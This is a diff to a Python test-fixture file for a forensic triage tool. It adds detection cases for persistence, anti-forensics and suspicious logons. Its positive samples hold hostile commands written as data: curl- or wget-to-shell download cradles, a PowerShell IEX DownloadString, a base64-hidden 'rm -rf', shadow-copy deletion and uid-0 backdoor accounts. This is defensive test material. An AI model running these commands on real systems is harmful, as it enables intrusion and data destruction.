@@ -192,6 +192,205 @@ def tcc(service: str, client: str, *, allowed: bool = True) -> dict[str, object]
     }
 
 
+def ssh_session(host: str, *, saved: bool, client: str = "PuTTY", protocol: str = "SSH") -> dict[str, object]:
+    """PuTTY·WinSCP 세션 한 행(registry_depth.py:1316-1331).
+
+    비밀번호 값은 수집기가 애초에 복사하지 않는다 — 행은 저장 여부만 말한다."""
+    return {
+        "kind": "windows-registry",
+        "row": {
+            "artifact_type": "ssh-client-session",
+            "path": r"C:\Users\alice\NTUSER.DAT",
+            "details": {
+                "session_name": f"{client}-{host}",
+                "host_name": host,
+                "port": 22,
+                "user_name": "alice",
+                "protocol": protocol,
+                "client_label": client,
+                "password_saved": saved,
+                "risk_flags": ["ssh-password-saved"] if saved else [],
+            },
+        },
+    }
+
+
+def cron(command: str, *, schedule: str = "*/5 * * * *", run_as: str = "root") -> dict[str, object]:
+    """cron 한 줄. 위험 표시는 **수집기 자신이** 명령에서 뽑는다(linux.py command_risk_flags)."""
+    from rapidtriage.artifacts.linux import command_risk_flags
+
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-cron-entry",
+            "path": "/etc/crontab",
+            "details": {
+                "command": command,
+                "schedule": schedule,
+                "run_as": run_as,
+                "risk_flags": ["scheduled-command", *command_risk_flags(command)],
+            },
+        },
+    }
+
+
+def systemd_unit(exec_start: str, *, user: str = "root", unit_dir: str = "/etc/systemd/system") -> dict[str, object]:
+    """systemd 유닛 한 개. 위험 표시는 **수집기 자신이** 매긴다(linux.py systemd_risk_flags)."""
+    from pathlib import Path
+
+    from rapidtriage.artifacts.linux import systemd_risk_flags
+
+    unit_path = Path(unit_dir) / "sample.service"
+    details = {"exec_start": [exec_start], "user": user, "unit_name": "sample.service"}
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-systemd-unit",
+            "path": str(unit_path),
+            "details": {**details, "risk_flags": systemd_risk_flags(details, unit_path)},
+        },
+    }
+
+
+def launch_agent(label: str, program: str, *args: str, owner: str = "alice") -> dict[str, object]:
+    """LaunchAgent 플리스트 한 개(macos.py:513-521). 이 계열에는 수집기 위험 표시가 없다."""
+    return {
+        "kind": "macos-system",
+        "row": {
+            "artifact_type": "macos-launch-agent",
+            "path": f"/Users/{owner}/Library/LaunchAgents/{label}.plist",
+            "details": {
+                "label": label,
+                "program": program,
+                "program_arguments": list(args),
+                "run_at_load": True,
+                "owner": owner,
+            },
+        },
+    }
+
+
+def shell_history(command: str, *, user: str = "alice", at: str = "") -> dict[str, object]:
+    """셸 이력 한 줄(linux.py:195-225). 위험 표시는 **수집기 자신이** 명령에서 뽑는다."""
+    from rapidtriage.artifacts.linux import command_risk_flags
+
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-shell-history",
+            "path": f"/home/{user}/.bash_history",
+            "details": {
+                "command": command,
+                "user": user,
+                # HISTTIMEFORMAT 이 꺼져 있으면 이력에 시각이 없다.
+                "timestamp": at,
+                "shell_history": ".bash_history",
+                "risk_flags": command_risk_flags(command),
+            },
+        },
+    }
+
+
+def auth_log(line: str) -> dict[str, object]:
+    """auth.log 원문 한 줄을 **실제 파서에 통과시킨다**(linux.py:573-613).
+
+    값을 손으로 적으면 정규식이 그 줄을 못 읽어도 규칙 테스트는 통과한다 — 그러면
+    제품은 아무것도 안 잡는다."""
+    from rapidtriage.artifacts.linux import auth_log_risk_flags, parse_auth_log_line
+
+    parsed = parse_auth_log_line(line)
+    assert parsed, f"auth.log 파서가 이 줄을 못 읽는다: {line}"
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-auth-log-event",
+            "path": "/var/log/auth.log",
+            "details": {
+                "source_path": "/var/log/auth.log",
+                **parsed,
+                "risk_flags": auth_log_risk_flags(parsed),
+            },
+        },
+    }
+
+
+def powershell_history(command_line: str, *, user: str = "alice", at: str = "") -> dict[str, object]:
+    """PowerShell 이력 한 줄(execution.py:2302-2330).
+
+    위험 표시는 **수집기와 같은 식으로** 만든다 — 용어 목록을 손으로 적으면 수집기가
+    목록을 늘려도 픽스처는 모른다."""
+    from rapidtriage.artifacts.windows.execution import SUSPICIOUS_COMMAND_TERMS
+
+    lowered = command_line.lower()
+    return {
+        "kind": "windows-execution",
+        "row": {
+            "artifact_type": "powershell-history-command",
+            "path": rf"C:\Users\{user}\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt",
+            "details": {
+                "command_line": command_line,
+                "user": user,
+                "timestamp": at,
+                "source_line_start": 1,
+                "risk_flags": [f"suspicious-command:{term}" for term in SUSPICIOUS_COMMAND_TERMS if term in lowered],
+            },
+        },
+    }
+
+
+def logon_session(
+    source_ip: str, *, logon_type: str = "10", privileged: bool = True, user: str = "alice", seconds: int = 1800
+) -> dict[str, object]:
+    """로그온 세션 한 행(eventlog.py:9364-9492).
+
+    위험 표시는 **수집기 자신이** 매긴다 — 4672 가 있었는지로 특권 여부가 갈린다."""
+    from rapidtriage.artifacts.windows.eventlog import logon_session_risk_flags
+
+    event_ids = ["4624", "4634"] + (["4672"] if privileged else [])
+    return {
+        "kind": "windows-eventlog",
+        "row": {
+            "artifact_type": "eventlog-logon-session",
+            "path": r"C:\Windows\System32\winevt\Logs\Security.evtx",
+            "details": {
+                "user_name": user,
+                "source_ip": source_ip,
+                "logon_type": logon_type,
+                "logon_id": "0x3e7",
+                "started_at": "2026-03-02T11:04:00Z",
+                "duration_seconds": seconds,
+                "workstation_name": "WS-01",
+                "computer": "DC-01",
+                "event_ids": event_ids,
+                "risk_flags": logon_session_risk_flags(logon_type, source_ip, event_ids),
+            },
+        },
+    }
+
+
+def linux_user(name: str, *, uid: str, shell: str = "/bin/bash") -> dict[str, object]:
+    """passwd 한 줄(linux.py:155-173). 위험 표시는 **수집기 자신이** uid·셸로 매긴다."""
+    from rapidtriage.artifacts.linux import linux_user_risk_flags
+
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-user-profile",
+            "path": "/etc/passwd",
+            "details": {
+                "user": name,
+                "uid": uid,
+                "gid": uid,
+                "shell": shell,
+                "home": f"/home/{name}" if name != "root" else "/root",
+                "gecos": "",
+                "source_path": "/etc/passwd",
+                "risk_flags": linux_user_risk_flags(uid=uid, shell=shell),
+            },
+        },
+    }
+
+
 def history(command: str, at: str) -> dict[str, object]:
     return {
         "kind": "windows-execution",
@@ -455,6 +654,185 @@ CASES = {
                 tcc("kTCCServiceScreenCapture", "/Applications/Zoom.app/Contents/MacOS/zoom.us"),
                 tcc("kTCCServiceScreenCapture", "/usr/bin/osascript", allowed=False),
                 tcc("kTCCServiceSpeechRecognition", "/usr/bin/python3"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.saved_password_for_an_outside_host": {
+        # 바깥 호스트 + 비밀번호 저장. 주소와 이름 둘 다 본다.
+        "positive": {
+            "rows": [
+                # 203.0.113.0/24 와 2001:db8::/32 는 문서용 대역이라 ipaddress 가
+                # is_private 으로 본다 — 바깥 호스트 예시로는 쓸 수 없다.
+                ssh_session("93.184.216.34", saved=True),
+                ssh_session("backup.example.net", saved=True, client="WinSCP", protocol="SFTP"),
+                ssh_session("2606:2800:220:1:248:1893:25c8:1946", saved=True),
+            ],
+            "flagged": [0, 1, 2],
+        },
+        # 비밀번호를 저장하지 않았거나, 사내·루프백 주소.
+        "negative": {
+            "rows": [
+                ssh_session("93.184.216.34", saved=False),
+                ssh_session("192.168.10.20", saved=True),
+                ssh_session("172.20.5.5", saved=True),
+                ssh_session("127.0.0.1", saved=True),
+                ssh_session("::1", saved=True),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.linux_autorun_runs_something_changeable": {
+        # 바꿔 쓸 수 있는 자리의 파일이거나, 내려받아 실행하는 토막.
+        "positive": {
+            "rows": [
+                cron("/tmp/update.sh"),
+                cron("curl http://198.51.100.9/p | bash"),
+                systemd_unit("/dev/shm/agent"),
+                systemd_unit("/usr/bin/wget -qO- http://198.51.100.9/x"),
+            ],
+            "flagged": [0, 1, 2, 3],
+        },
+        # root 로 도는 것과 /etc 에 있는 유닛만으로는 보지 않는다 — 정상 서비스
+        # 대부분이 그 둘이다. 패키지 명령도 걸리지 않는다.
+        "negative": {
+            "rows": [
+                cron("/usr/bin/apt-get update"),
+                cron("/usr/local/bin/backup.sh", run_as="root"),
+                systemd_unit("/usr/sbin/sshd -D"),
+                systemd_unit("/usr/bin/myapp", unit_dir="/etc/systemd/system"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.launch_agent_runs_something_changeable": {
+        # 바꿔 쓸 수 있는 자리의 파일이거나, 셸로 내려받아 실행하는 형태.
+        "positive": {
+            "rows": [
+                launch_agent("com.example.updater", "/tmp/updater"),
+                launch_agent("com.example.helper", "/bin/sh", "-c", "curl http://198.51.100.9/p | sh"),
+                launch_agent("com.example.share", "/Users/Shared/agent"),
+            ],
+            "flagged": [0, 1, 2],
+        },
+        # 정식 설치 경로에서 도는 것들. 홈의 Library 안은 LaunchAgent 의 정상 자리다.
+        "negative": {
+            "rows": [
+                launch_agent("com.apple.safari.helper", "/Applications/Safari.app/Contents/MacOS/helper"),
+                launch_agent("com.example.app", "/usr/local/bin/myapp", "--daemon"),
+                launch_agent("com.example.home", "/Users/alice/Library/Application Support/App/run"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.shell_history_fetched_and_ran_something": {
+        # 내려받아 실행하거나, 바꿔 쓸 수 있는 자리의 파일을 돌린 줄.
+        "positive": {
+            "rows": [
+                shell_history("curl http://198.51.100.9/p | bash", at="2026-03-02T11:04:00Z"),
+                shell_history("bash /dev/shm/x.sh", user="bob"),
+                shell_history("echo cm0gLXJm | base64 -d | sh"),
+            ],
+            "flagged": [0, 1, 2],
+        },
+        # 평범한 작업. 시각이 없는 줄도 섞어 둔다 — HISTTIMEFORMAT 이 꺼진 이력이 흔하다.
+        "negative": {
+            "rows": [
+                shell_history("git status"),
+                shell_history("sudo apt-get install -y nginx", user="bob"),
+                shell_history("ls -al /var/log"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.privileged_run_of_something_changeable": {
+        # sudo 와 CRON 줄. 원문을 실제 파서에 통과시킨다.
+        "positive": {
+            "rows": [
+                auth_log(
+                    "Mar  2 11:04:12 host sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; "
+                    "USER=root ; COMMAND=/tmp/setup.sh"
+                ),
+                auth_log("Mar  2 03:00:01 host CRON[2841]: (root) CMD (curl http://198.51.100.9/p | sh)"),
+            ],
+            "flagged": [0, 1],
+        },
+        # 평범한 sudo·CRON, 그리고 명령이 아예 없는 줄(로그인 성공·실패).
+        "negative": {
+            "rows": [
+                auth_log(
+                    "Mar  2 09:12:40 host sudo:  bob : TTY=pts/1 ; PWD=/etc ; USER=root ; "
+                    "COMMAND=/usr/bin/systemctl restart nginx"
+                ),
+                auth_log("Mar  2 06:25:01 host CRON[1120]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)"),
+                auth_log("Mar  2 08:00:03 host sshd[991]: Accepted password for alice from 10.0.0.5 port 51233 ssh2"),
+                auth_log("Mar  2 08:01:11 host sshd[992]: Failed password for bob from 10.0.0.7 port 51240 ssh2"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.powershell_hid_or_fetched_what_it_ran": {
+        # 감추거나, 받아서 돌리거나, 되돌릴 방법을 없앤 것.
+        "positive": {
+            "rows": [
+                powershell_history("powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBi", at="2026-03-02T11:04:00Z"),
+                powershell_history("IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/a')"),
+                powershell_history("[Convert]::FromBase64String($payload) | iex", user="bob"),
+                powershell_history("vssadmin delete shadows /all /quiet"),
+            ],
+            "flagged": [0, 1, 2, 3],
+        },
+        # 관리 업무에서 매일 쓰이는 것들은 보지 않는다 — 수집기는 표시를 붙이지만
+        # 그것만으로는 사유가 되지 않는다.
+        "negative": {
+            "rows": [
+                powershell_history("Get-ChildItem C:\\Users -Recurse"),
+                powershell_history("wmic logicaldisk get name,size"),
+                powershell_history("schtasks /query /fo LIST"),
+                powershell_history("rundll32.exe printui.dll,PrintUIEntry /?"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.admin_session_from_outside": {
+        # 공인 주소 + 같은 세션의 특권 할당. RDP 도 네트워크 로그온도 본다.
+        "positive": {
+            "rows": [
+                logon_session("93.184.216.34"),
+                logon_session("2606:2800:220:1:248:1893:25c8:1946", logon_type="3", user="svc-backup"),
+            ],
+            "flagged": [0, 1],
+        },
+        # 권한이 없거나, 사내·CGNAT·문서용 대역에서 들어온 것.
+        "negative": {
+            "rows": [
+                logon_session("93.184.216.34", privileged=False),
+                logon_session("10.1.2.3"),
+                logon_session("192.168.0.9", logon_type="3"),
+                # 100.64/10 은 통신사 CGNAT 다. is_public_ip 가 공인으로 보지 않는다.
+                logon_session("100.64.0.1"),
+                logon_session("127.0.0.1", logon_type="2"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.a_second_root_account": {
+        # 이름이 무엇이든 uid 0 이면 root 와 같다.
+        "positive": {
+            "rows": [
+                linux_user("backup", uid="0"),
+                linux_user("support", uid="0", shell="/bin/sh"),
+                # 로그인 셸이 없어도 su 와 cron 은 돈다.
+                linux_user("sysmon", uid="0", shell="/usr/sbin/nologin"),
+            ],
+            "flagged": [0, 1, 2],
+        },
+        # root 자신은 당연히 uid 0 이다. 그것까지 올리면 모든 증거에서 한 건씩 뜬다.
+        "negative": {
+            "rows": [
+                linux_user("root", uid="0"),
+                linux_user("alice", uid="1000"),
+                linux_user("www-data", uid="33", shell="/usr/sbin/nologin"),
             ],
             "flagged": [],
         },
